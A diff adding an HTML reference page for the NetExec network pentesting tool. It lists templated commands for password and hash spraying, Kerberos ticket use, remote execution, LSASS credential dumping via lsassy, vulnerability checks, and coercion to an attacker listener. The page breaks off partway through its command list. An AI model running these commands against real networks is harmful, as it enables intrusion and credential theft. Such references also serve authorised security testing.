@@ -1,0 +1,529 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>NetExec Command Reference</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600&family=IBM+Plex+Sans:wght@400;500;600&display=swap');
+:root{--bg:#0a0e14;--bg2:#0d1117;--bg3:#161b22;--card:#1a1f27;--border:#30363d;--text:#e6edf3;--text2:#8b949e;--muted:#6e7681;--green:#3fb950;--blue:#58a6ff;--purple:#a371f7;--orange:#f0883e;--red:#f85149;--yellow:#d29922;--cyan:#39c5cf;--mono:'JetBrains Mono',monospace;--sans:'IBM Plex Sans',sans-serif}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:var(--sans);background:var(--bg);color:var(--text);line-height:1.5}
+::-webkit-scrollbar{width:8px}::-webkit-scrollbar-track{background:#21262d}::-webkit-scrollbar-thumb{background:#484f58;border-radius:4px}
+.app{display:flex;min-height:100vh}
+.sidebar{width:260px;background:var(--bg2);border-right:1px solid var(--border);position:fixed;height:100vh;overflow-y:auto;z-index:100}
+.sidebar-header{padding:16px;border-bottom:1px solid var(--border);background:linear-gradient(135deg,var(--bg3),var(--bg2))}
+.logo{display:flex;align-items:center;gap:10px}
+.logo-icon{width:36px;height:36px;background:linear-gradient(135deg,var(--green),var(--cyan));border-radius:8px;display:flex;align-items:center;justify-content:center;font-family:var(--mono);font-weight:700;color:var(--bg)}
+.logo-text{font-family:var(--mono);font-weight:700;font-size:16px}
+.logo-sub{font-size:10px;color:var(--muted);text-transform:uppercase;letter-spacing:1px}
+.sidebar-content{padding:12px}
+.filter-section{margin-bottom:20px}
+.filter-title{font-size:10px;font-weight:600;color:var(--muted);text-transform:uppercase;letter-spacing:1px;margin-bottom:8px;display:flex;align-items:center;gap:6px}
+.filter-title::before{content:'';width:3px;height:10px;background:var(--green);border-radius:2px}
+.filter-options{display:flex;flex-direction:column;gap:3px}
+.filter-opt{display:flex;align-items:center;gap:8px;padding:6px 10px;border-radius:4px;cursor:pointer;transition:.15s;border:1px solid transparent;font-size:12px}
+.filter-opt:hover{background:var(--bg3)}
+.filter-opt.active{background:var(--bg3);border-color:var(--green)}
+.filter-opt input{appearance:none;width:14px;height:14px;border:2px solid var(--border);border-radius:3px;background:var(--bg);cursor:pointer;position:relative}
+.filter-opt input:checked{background:var(--green);border-color:var(--green)}
+.filter-opt input:checked::after{content:'✓';position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);color:var(--bg);font-size:9px;font-weight:700}
+.filter-label{color:var(--text2);flex:1}
+.filter-count{font-size:10px;font-family:var(--mono);color:var(--muted);background:var(--bg);padding:2px 5px;border-radius:3px}
+.sidebar-footer{padding:12px;border-top:1px solid var(--border);background:var(--bg3)}
+.reset-btn{width:100%;padding:8px;background:transparent;border:1px solid var(--border);border-radius:4px;color:var(--text2);font-size:12px;cursor:pointer;transition:.15s}
+.reset-btn:hover{border-color:var(--red);color:var(--red)}
+.main{flex:1;margin-left:260px;display:flex;flex-direction:column}
+.topbar{height:56px;background:var(--bg2);border-bottom:1px solid var(--border);position:sticky;top:0;z-index:50;display:flex;align-items:center;padding:0 20px;gap:16px}
+.search-box{flex:1;max-width:400px;position:relative}
+.search-box::before{content:'🔍';position:absolute;left:12px;top:50%;transform:translateY(-50%);font-size:12px}
+.search-input{width:100%;padding:8px 12px 8px 36px;background:var(--bg3);border:1px solid var(--border);border-radius:6px;color:var(--text);font-size:13px}
+.search-input:focus{outline:none;border-color:var(--green)}
+.counter{font-family:var(--mono);font-size:12px;color:var(--text2);white-space:nowrap}
+.counter .num{color:var(--green);font-weight:600}
+.mode-toggle{display:flex;background:var(--bg3);border-radius:6px;padding:3px;gap:3px}
+.mode-btn{padding:6px 12px;background:transparent;border:none;border-radius:4px;color:var(--text2);font-size:11px;font-weight:500;cursor:pointer;transition:.15s;white-space:nowrap}
+.mode-btn:hover{color:var(--text)}
+.mode-btn.active{background:var(--green);color:var(--bg)}
+.content{flex:1;padding:20px}
+.category{margin-bottom:28px}
+.cat-header{display:flex;align-items:center;gap:10px;margin-bottom:12px;padding-bottom:10px;border-bottom:1px solid var(--border)}
+.cat-icon{width:28px;height:28px;border-radius:6px;display:flex;align-items:center;justify-content:center;font-size:12px}
+.cat-title{font-size:16px;font-weight:600}
+.cat-count{font-family:var(--mono);font-size:11px;color:var(--muted);background:var(--bg3);padding:3px 8px;border-radius:10px}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(380px,1fr));gap:12px}
+.card{background:var(--card);border:1px solid var(--border);border-radius:6px;overflow:hidden;transition:.2s}
+.card:hover{border-color:var(--green);box-shadow:0 4px 16px rgba(0,0,0,.3);transform:translateY(-2px)}
+.card-head{padding:12px;border-bottom:1px solid var(--border)}
+.badges{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:6px}
+.badge{padding:2px 6px;border-radius:3px;font-size:9px;font-weight:600;text-transform:uppercase;letter-spacing:.3px}
+.b-proto{background:var(--bg3);color:var(--cyan);border:1px solid var(--cyan)}
+.b-phase{color:var(--bg)}
+.b-phase.setup{background:var(--cyan)}.b-phase.recon{background:var(--blue)}.b-phase.enum{background:var(--purple)}.b-phase.cred{background:var(--yellow)}.b-phase.exploit{background:var(--orange)}.b-phase.post{background:var(--red)}
+.b-noise{border:1px solid}
+.b-noise.low{color:var(--green);border-color:var(--green);background:rgba(63,185,80,.1)}
+.b-noise.medium{color:var(--yellow);border-color:var(--yellow);background:rgba(210,153,34,.1)}
+.b-noise.high{color:var(--red);border-color:var(--red);background:rgba(248,81,73,.1)}
+.card-title{font-size:13px;font-weight:600;margin-bottom:4px}
+.card-purpose{font-size:11px;color:var(--text2)}
+.card-body{padding:12px}
+.reqs{display:flex;flex-wrap:wrap;gap:10px;margin-bottom:10px;font-size:10px}
+.req-label{color:var(--muted)}
+.req-val{color:var(--text2);font-weight:500}
+.cmd-tpl{background:var(--bg);border:1px solid var(--border);border-radius:4px;padding:10px;font-family:var(--mono);font-size:11px;color:var(--green);overflow-x:auto;white-space:pre-wrap;word-break:break-all}
+.cmd-tpl .ph{color:var(--orange);font-weight:600}
+.gen-section{padding:12px;border-top:1px solid var(--border);background:var(--bg3)}
+.gen-title{font-size:10px;font-weight:600;color:var(--muted);text-transform:uppercase;letter-spacing:1px;margin-bottom:10px}
+.gen-inputs{display:grid;grid-template-columns:repeat(auto-fill,minmax(120px,1fr));gap:6px;margin-bottom:10px}
+.gen-group{display:flex;flex-direction:column;gap:3px}
+.gen-label{font-size:9px;color:var(--muted);font-family:var(--mono)}
+.gen-input{padding:6px 8px;background:var(--bg);border:1px solid var(--border);border-radius:3px;color:var(--orange);font-family:var(--mono);font-size:11px}
+.gen-input:focus{outline:none;border-color:var(--orange)}
+.gen-output{background:var(--bg);border:1px solid var(--green);border-radius:4px;padding:10px;font-family:var(--mono);font-size:11px;color:var(--green);margin-bottom:10px;overflow-x:auto;white-space:pre-wrap;word-break:break-all}
+.gen-output .filled{color:var(--cyan);font-weight:600}
+.copy-btn{width:100%;padding:8px;background:#238636;border:none;border-radius:4px;color:var(--text);font-size:11px;font-weight:600;cursor:pointer;transition:.15s;display:flex;align-items:center;justify-content:center;gap:6px}
+.copy-btn:hover{background:var(--green);color:var(--bg)}
+.copy-btn.copied{background:var(--cyan)}
+.details{border-top:1px solid var(--border)}
+.details-toggle{width:100%;padding:8px;background:transparent;border:none;color:var(--muted);font-size:10px;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:4px;transition:.15s}
+.details-toggle:hover{color:var(--text2);background:var(--bg3)}
+.details-toggle .arrow{transition:.15s}
+.details-toggle.expanded .arrow{transform:rotate(180deg)}
+.details-content{display:none;padding:12px;background:var(--bg3);font-size:11px}
+.details-content.show{display:block}
+.detail-row{display:flex;margin-bottom:6px}
+.detail-label{width:80px;color:var(--muted)}
+.detail-val{flex:1;color:var(--text2)}
+.empty{text-align:center;padding:48px 16px;color:var(--muted)}
+.empty-icon{font-size:36px;margin-bottom:12px;opacity:.5}
+.empty-title{font-size:16px;font-weight:600;color:var(--text2);margin-bottom:6px}
+.toast{position:fixed;bottom:20px;right:20px;padding:10px 16px;background:var(--green);color:var(--bg);border-radius:6px;font-weight:600;font-size:12px;z-index:1000;opacity:0;transform:translateY(16px);transition:.2s;pointer-events:none}
+.toast.show{opacity:1;transform:translateY(0)}
+body.mode-quick .gen-section,body.mode-quick .details,body.mode-quick .card-purpose,body.mode-quick .reqs{display:none}
+body.mode-learning .details-content{display:block}
+body.mode-generator .gen-section{background:var(--bg2);border-top:2px solid var(--green)}
+.cat-installation .cat-icon{background:var(--cyan);color:var(--bg)}.cat-general .cat-icon{background:var(--blue);color:var(--bg)}.cat-smb .cat-icon{background:var(--purple);color:var(--bg)}.cat-ldap .cat-icon{background:var(--orange);color:var(--bg)}.cat-winrm .cat-icon{background:var(--cyan);color:var(--bg)}.cat-mssql .cat-icon{background:var(--yellow);color:var(--bg)}.cat-ssh .cat-icon{background:var(--green);color:var(--bg)}.cat-ftp .cat-icon{background:var(--blue);color:var(--bg)}.cat-rdp .cat-icon{background:var(--red);color:var(--bg)}.cat-wmi .cat-icon{background:var(--purple);color:var(--bg)}.cat-nfs .cat-icon{background:var(--orange);color:var(--bg)}.cat-external .cat-icon{background:var(--muted);color:var(--bg)}
+@media(max-width:1024px){.sidebar{transform:translateX(-100%)}.main{margin-left:0}.grid{grid-template-columns:1fr}}
+</style>
+</head>
+<body class="mode-learning">
+<div class="app">
+<aside class="sidebar">
+<div class="sidebar-header"><div class="logo"><div class="logo-icon">NX</div><div><div class="logo-text">NetExec</div><div class="logo-sub">Command Reference</div></div></div></div>
+<div class="sidebar-content">
+<div class="filter-section"><div class="filter-title">Protocol</div><div class="filter-options" id="f-proto"></div></div>
+<div class="filter-section"><div class="filter-title">Attack Phase</div><div class="filter-options" id="f-phase"></div></div>
+<div class="filter-section"><div class="filter-title">Access Level</div><div class="filter-options" id="f-access"></div></div>
+<div class="filter-section"><div class="filter-title">Credential Type</div><div class="filter-options" id="f-cred"></div></div>
+<div class="filter-section"><div class="filter-title">Noise Level</div><div class="filter-options" id="f-noise"></div></div>
+</div>
+<div class="sidebar-footer"><button class="reset-btn" onclick="resetFilters()">↺ Reset All Filters</button></div>
+</aside>
+<div class="main">
+<header class="topbar">
+<div class="search-box"><input type="text" class="search-input" id="search" placeholder="Search commands..."></div>
+<div class="counter">Showing <span class="num" id="count">0</span> of <span class="num" id="total">0</span></div>
+<div class="mode-toggle">
+<button class="mode-btn active" data-mode="learning" onclick="setMode('learning')">Learning</button>
+<button class="mode-btn" data-mode="quick" onclick="setMode('quick')">Quick Ref</button>
+<button class="mode-btn" data-mode="generator" onclick="setMode('generator')">Generator</button>
+</div>
+</header>
+<main class="content" id="content"></main>
+</div>
+</div>
+<div class="toast" id="toast">Copied!</div>
+<script>
+const cmds=[
+{id:1,n:"Install Rust",cat:"Installation & Setup",sub:"Unix/pipx",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install Rust (required dependency)",cmd:"curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh"},
+{id:2,n:"Install pipx and git",cat:"Installation & Setup",sub:"Unix/pipx",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install pipx and git",cmd:"sudo apt install pipx git"},
+{id:3,n:"Configure pipx PATH",cat:"Installation & Setup",sub:"Unix/pipx",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Add pipx to PATH",cmd:"pipx ensurepath"},
+{id:4,n:"Install NetExec",cat:"Installation & Setup",sub:"Unix/pipx",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install NetExec from GitHub",cmd:"pipx install git+https://github.com/Pennyw0rth/NetExec"},
+{id:5,n:"Run NetExec",cat:"Installation & Setup",sub:"Unix/pipx",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Execute NetExec",cmd:"NetExec"},
+{id:6,n:"NetExec Database",cat:"Installation & Setup",sub:"Unix/pipx",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Access NetExec database",cmd:"nxcdb"},
+{id:7,n:"Update NetExec",cat:"Installation & Setup",sub:"Unix/pipx",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Upgrade to latest version",cmd:"pipx upgrade netexec"},
+{id:8,n:"Reinstall NetExec",cat:"Installation & Setup",sub:"Unix/pipx",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Force reinstall latest",cmd:"pipx reinstall netexec"},
+{id:9,n:"Kali apt update",cat:"Installation & Setup",sub:"Kali",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Update package lists",cmd:"apt update"},
+{id:10,n:"Kali install",cat:"Installation & Setup",sub:"Kali",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install on Kali",cmd:"apt install netexec"},
+{id:11,n:"BlackArch install",cat:"Installation & Setup",sub:"BlackArch",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install on BlackArch",cmd:"pacman -Syu netexec"},
+{id:12,n:"ParrotSec update",cat:"Installation & Setup",sub:"ParrotSec",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Update ParrotSec",cmd:"apt update"},
+{id:13,n:"ParrotSec install",cat:"Installation & Setup",sub:"ParrotSec",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install on ParrotSec",cmd:"apt install netexec"},
+{id:14,n:"Dev UV Install Rust",cat:"Installation & Setup",sub:"Dev UV",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install Rust for dev",cmd:"curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh"},
+{id:15,n:"Dev UV Install tools",cat:"Installation & Setup",sub:"Dev UV",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install pipx git",cmd:"apt install pipx git && pipx ensurepath"},
+{id:16,n:"Dev UV Install UV",cat:"Installation & Setup",sub:"Dev UV",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install UV manager",cmd:"pipx install uv"},
+{id:17,n:"Dev UV Clone repo",cat:"Installation & Setup",sub:"Dev UV",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Clone NetExec repo",cmd:"git clone https://github.com/Pennyw0rth/NetExec && cd NetExec"},
+{id:18,n:"Dev UV Run",cat:"Installation & Setup",sub:"Dev UV",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install and run with UV",cmd:"uv tool install . && uv run netexec"},
+{id:19,n:"Dev Poetry Install",cat:"Installation & Setup",sub:"Dev Poetry",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install Poetry",cmd:"pipx install poetry"},
+{id:20,n:"Dev Poetry Plugin",cat:"Installation & Setup",sub:"Dev Poetry",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Add versioning plugin",cmd:'poetry self add "poetry-dynamic-versioning[plugin]" && poetry dynamic-versioning enable'},
+{id:21,n:"Dev Poetry Run",cat:"Installation & Setup",sub:"Dev Poetry",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install and run",cmd:"poetry install && poetry run NetExec"},
+{id:22,n:"Windows pipx",cat:"Installation & Setup",sub:"Windows",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install pipx on Windows",cmd:"pip install pipx && python -m pipx ensurepath"},
+{id:23,n:"Windows NetExec",cat:"Installation & Setup",sub:"Windows",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Install on Windows",cmd:"python -m pipx install git+https://github.com/Pennyw0rth/NetExec"},
+{id:24,n:"Windows Long Paths",cat:"Installation & Setup",sub:"Windows",proto:"Setup",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Enable long paths",cmd:'REG ADD "HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\FileSystem" /v LongPathsEnabled /t REG_DWORD /d 1 /f'},
+{id:25,n:"General Help",cat:"General Commands",sub:"Help",proto:"General",ph:"recon",noise:"low",acc:"Local",cred:"None",purp:"Show general help",cmd:"nxc --help"},
+{id:26,n:"Protocol Help",cat:"General Commands",sub:"Help",proto:"General",ph:"recon",noise:"low",acc:"Local",cred:"None",purp:"Protocol-specific help",cmd:"nxc <PROTOCOL> --help"},
+{id:27,n:"List Modules",cat:"General Commands",sub:"Help",proto:"General",ph:"recon",noise:"low",acc:"Local",cred:"None",purp:"List available modules",cmd:"nxc <PROTOCOL> -L"},
+{id:28,n:"Module Options",cat:"General Commands",sub:"Help",proto:"General",ph:"recon",noise:"low",acc:"Local",cred:"None",purp:"Show module options",cmd:"nxc <PROTOCOL> -M <MODULE> --options"},
+{id:29,n:"Target Hostname",cat:"General Commands",sub:"Targets",proto:"General",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"Single hostname target",cmd:"nxc <PROTOCOL> <HOSTNAME>"},
+{id:30,n:"Target Multiple IPs",cat:"General Commands",sub:"Targets",proto:"General",ph:"recon",noise:"medium",acc:"Network",cred:"None",purp:"Multiple IP addresses",cmd:"nxc <PROTOCOL> <IP1> <IP2>"},
+{id:31,n:"Target CIDR",cat:"General Commands",sub:"Targets",proto:"General",ph:"recon",noise:"high",acc:"Network",cred:"None",purp:"Target subnet",cmd:"nxc <PROTOCOL> <IP>/24"},
+{id:32,n:"Target Range",cat:"General Commands",sub:"Targets",proto:"General",ph:"recon",noise:"high",acc:"Network",cred:"None",purp:"IP address range",cmd:"nxc <PROTOCOL> <IP_START>-<IP_END>"},
+{id:33,n:"Target File",cat:"General Commands",sub:"Targets",proto:"General",ph:"recon",noise:"medium",acc:"Network",cred:"None",purp:"Targets from file",cmd:"nxc <PROTOCOL> <TARGETS_FILE>"},
+{id:34,n:"Basic Auth",cat:"General Commands",sub:"Credentials",proto:"General",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Username and password auth",cmd:"nxc <PROTOCOL> <TARGET> -u <USER> -p <PASS>"},
+{id:35,n:"Auth Special Chars",cat:"General Commands",sub:"Credentials",proto:"General",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Password with special chars",cmd:"nxc <PROTOCOL> <TARGET> -u <USER> -p '<PASS>'"},
+{id:36,n:"Auth Dash Creds",cat:"General Commands",sub:"Credentials",proto:"General",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Creds starting with dash",cmd:"nxc <PROTOCOL> <TARGET> -u='-<USER>' -p='-<PASS>'"},
+{id:37,n:"Auth from DB",cat:"General Commands",sub:"Credentials",proto:"General",ph:"enum",noise:"medium",acc:"Network",cred:"Database",purp:"Use credential from database",cmd:"nxc <PROTOCOL> <TARGET> -id <CRED_ID>"},
+{id:38,n:"Users from File",cat:"General Commands",sub:"Credentials",proto:"General",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Load usernames from file",cmd:"nxc <PROTOCOL> <TARGET> -u <USERS_FILE> -p <PASS>"},
+{id:39,n:"Spray Multi Users",cat:"General Commands",sub:"Brute Force",proto:"General",ph:"cred",noise:"high",acc:"Network",cred:"Password",purp:"Spray password to users",cmd:"nxc <PROTOCOL> <TARGET> -u <USER1> <USER2> -p <PASS>"},
+{id:40,n:"Spray Multi Passwords",cat:"General Commands",sub:"Brute Force",proto:"General",ph:"cred",noise:"high",acc:"Network",cred:"Password",purp:"Try multiple passwords",cmd:"nxc <PROTOCOL> <TARGET> -u <USER> -p <PASS1> <PASS2>"},
+{id:41,n:"Spray from Files",cat:"General Commands",sub:"Brute Force",proto:"General",ph:"cred",noise:"high",acc:"Network",cred:"Password",purp:"Files for users/passwords",cmd:"nxc <PROTOCOL> <TARGET> -u <USERS_FILE> -p <PASSWORDS_FILE>"},
+{id:42,n:"Hash Spray",cat:"General Commands",sub:"Brute Force",proto:"General",ph:"cred",noise:"high",acc:"Network",cred:"Hash",purp:"Spray NTLM hashes",cmd:"nxc <PROTOCOL> <TARGET> -u <USERS_FILE> -H <HASHES_FILE>"},
+{id:43,n:"No Bruteforce",cat:"General Commands",sub:"Brute Force",proto:"General",ph:"cred",noise:"medium",acc:"Network",cred:"Password",purp:"One-to-one mapping",cmd:"nxc <PROTOCOL> <TARGET> -u <USERS_FILE> -p <PASSWORDS_FILE> --no-bruteforce"},
+{id:44,n:"Continue on Success",cat:"General Commands",sub:"Brute Force",proto:"General",ph:"cred",noise:"high",acc:"Network",cred:"Password",purp:"Continue after valid creds",cmd:"nxc <PROTOCOL> <TARGET> -u <USERS_FILE> -p <PASS> --continue-on-success"},
+{id:45,n:"Jitter Fixed",cat:"General Commands",sub:"Throttling",proto:"General",ph:"cred",noise:"low",acc:"Network",cred:"Password",purp:"Fixed delay between requests",cmd:"nxc <PROTOCOL> <TARGET> --jitter 3 -u <USERS_FILE> -p <PASSWORDS_FILE>"},
+{id:46,n:"Jitter Random",cat:"General Commands",sub:"Throttling",proto:"General",ph:"cred",noise:"low",acc:"Network",cred:"Password",purp:"Random delay",cmd:"nxc <PROTOCOL> <TARGET> --jitter 2-5 -u <USERS_FILE> -p <PASSWORDS_FILE>"},
+{id:47,n:"Kerberos Auth",cat:"General Commands",sub:"Kerberos",proto:"SMB",ph:"enum",noise:"medium",acc:"Domain",cred:"Password",purp:"Kerberos with password",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -k"},
+{id:48,n:"Export KRB5CCNAME",cat:"General Commands",sub:"Kerberos",proto:"General",ph:"setup",noise:"low",acc:"Local",cred:"Ticket",purp:"Set ticket cache",cmd:"export KRB5CCNAME=<CCACHE_FILE>"},
+{id:49,n:"Use Cached Ticket",cat:"General Commands",sub:"Kerberos",proto:"SMB",ph:"enum",noise:"medium",acc:"Domain",cred:"Ticket",purp:"Auth with cached ticket",cmd:"nxc smb <TARGET> --use-kcache"},
+{id:50,n:"Execute with Ticket",cat:"General Commands",sub:"Kerberos",proto:"SMB",ph:"exploit",noise:"high",acc:"Domain",cred:"Ticket",purp:"Run command with ticket",cmd:"nxc smb <TARGET> --use-kcache -x whoami"},
+{id:51,n:"LDAP Kerberos KDC",cat:"General Commands",sub:"Kerberos",proto:"LDAP",ph:"enum",noise:"medium",acc:"Domain",cred:"Ticket",purp:"LDAP with KDC host",cmd:"nxc ldap <TARGET> -k --kdcHost <KDC_HOST>"},
+{id:52,n:"PFX Cert Auth",cat:"General Commands",sub:"Certificates",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Certificate",purp:"Auth with PFX certificate",cmd:"nxc smb <TARGET> --pfx-cert <PFX_FILE> -u <USER>"},
+{id:53,n:"PFX with Password",cat:"General Commands",sub:"Certificates",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Certificate",purp:"PFX with password",cmd:"nxc smb <TARGET> --pfx-cert <PFX_FILE> --pfx-pass <PFX_PASS> -u <USER>"},
+{id:54,n:"Base64 PFX",cat:"General Commands",sub:"Certificates",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Certificate",purp:"Base64 encoded PFX",cmd:"nxc smb <TARGET> --pfx-base64 <PFX_B64> -u <USER>"},
+{id:55,n:"PEM Cert Auth",cat:"General Commands",sub:"Certificates",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Certificate",purp:"PEM cert and key",cmd:"nxc smb <TARGET> --pem-cert <PEM_CERT> --pem-key <PEM_KEY> -u <USER>"},
+{id:56,n:"Run Module",cat:"General Commands",sub:"Modules",proto:"General",ph:"post",noise:"medium",acc:"Network",cred:"Password",purp:"Execute a module",cmd:"nxc <PROTOCOL> <TARGET> -M <MODULE>"},
+{id:57,n:"Module with Auth",cat:"General Commands",sub:"Modules",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Module with credentials",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M lsassy"},
+{id:58,n:"Module Options",cat:"General Commands",sub:"Modules",proto:"General",ph:"post",noise:"medium",acc:"Network",cred:"Password",purp:"Module with custom options",cmd:"nxc <PROTOCOL> <TARGET> -M <MODULE> -o <OPTION>=<VALUE>"},
+{id:59,n:"Multiple Modules",cat:"General Commands",sub:"Modules",proto:"General",ph:"post",noise:"high",acc:"Network",cred:"Password",purp:"Run multiple modules",cmd:"nxc <PROTOCOL> <TARGET> -M <MODULE1> -M <MODULE2>"},
+{id:60,n:"Custom DNS",cat:"General Commands",sub:"DNS",proto:"General",ph:"enum",noise:"low",acc:"Network",cred:"Password",purp:"Use custom DNS server",cmd:"nxc <PROTOCOL> <TARGET> -u <USER> -p <PASS> --dns-server <DNS_IP>"},
+{id:61,n:"DNS Timeout",cat:"General Commands",sub:"DNS",proto:"General",ph:"enum",noise:"low",acc:"Network",cred:"Password",purp:"Set DNS timeout",cmd:"nxc <PROTOCOL> <TARGET> -u <USER> -p <PASS> --dns-timeout <SECONDS>"},
+{id:62,n:"DNS TCP",cat:"General Commands",sub:"DNS",proto:"General",ph:"enum",noise:"low",acc:"Network",cred:"Password",purp:"Use TCP for DNS",cmd:"nxc <PROTOCOL> <TARGET> -u <USER> -p <PASS> --dns-tcp"},
+{id:63,n:"Force IPv6",cat:"General Commands",sub:"DNS",proto:"General",ph:"enum",noise:"low",acc:"Network",cred:"Password",purp:"IPv6 connections",cmd:"nxc <PROTOCOL> <TARGET> -u <USER> -p <PASS> -6"},
+{id:64,n:"Database Shell",cat:"General Commands",sub:"Database",proto:"General",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Open database interface",cmd:"nxcdb"},
+{id:65,n:"Create Workspace",cat:"General Commands",sub:"Database",proto:"General",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Create new workspace",cmd:"workspace create <NAME>"},
+{id:66,n:"Switch Workspace",cat:"General Commands",sub:"Database",proto:"General",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Switch workspace",cmd:"workspace <NAME>"},
+{id:67,n:"List Workspaces",cat:"General Commands",sub:"Database",proto:"General",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"List workspaces",cmd:"workspace list"},
+{id:68,n:"Export Data",cat:"General Commands",sub:"Database",proto:"General",ph:"setup",noise:"low",acc:"Local",cred:"None",purp:"Export to CSV",cmd:"export shares detailed <OUTPUT_FILE>"},
+{id:69,n:"Log Output",cat:"General Commands",sub:"Logging",proto:"General",ph:"post",noise:"low",acc:"Network",cred:"None",purp:"Save to log file",cmd:"nxc <PROTOCOL> <TARGET> --log <FILENAME>"},
+{id:70,n:"Generate Hosts",cat:"General Commands",sub:"Logging",proto:"General",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"Generate hosts file",cmd:"nxc <PROTOCOL> <TARGET> --generate-hosts-file"},
+{id:71,n:"Generate krb5.conf",cat:"General Commands",sub:"Logging",proto:"SMB",ph:"setup",noise:"low",acc:"Network",cred:"Password",purp:"Generate Kerberos config",cmd:"netexec smb <TARGET> -u <USER> -p <PASS> --generate-krb5-file <PATH>"},
+{id:72,n:"Generate TGT",cat:"General Commands",sub:"Logging",proto:"SMB",ph:"cred",noise:"medium",acc:"Domain",cred:"Password",purp:"Generate TGT ticket",cmd:"netexec smb <TARGET> -u <USER> -p <PASS> --generate-tgt <PATH>"},
+{id:73,n:"Check ZeroLogon",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"CVE-2020-1472",cmd:"nxc smb <TARGET> -u '' -p '' -M zerologon"},
+{id:74,n:"Check noPAC",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"Password",purp:"CVE-2021-42278",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M nopac"},
+{id:75,n:"Check PrintNightmare",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"CVE-2021-34527",cmd:"nxc smb <TARGET> -u '' -p '' -M printnightmare"},
+{id:76,n:"Check SMBGhost",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"CVE-2020-0796",cmd:"nxc smb <TARGET> -u '' -p '' -M smbghost"},
+{id:77,n:"Check MS17-010",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"EternalBlue",cmd:"nxc smb <TARGET> -u '' -p '' -M ms17-010"},
+{id:78,n:"Check NTLM Reflection",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"Password",purp:"CVE-2025-33073",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M ntlm_reflection"},
+{id:79,n:"Coerce Plus",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"Check all coerce vulns",cmd:"nxc smb <TARGET> -u '' -p '' -M coerce_plus"},
+{id:80,n:"Coerce with Listener",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"exploit",noise:"medium",acc:"Network",cred:"None",purp:"Coerce with attacker IP",cmd:"nxc smb <TARGET> -u '' -p '' -M coerce_plus -o LISTENER=<ATTACKER_IP>"},
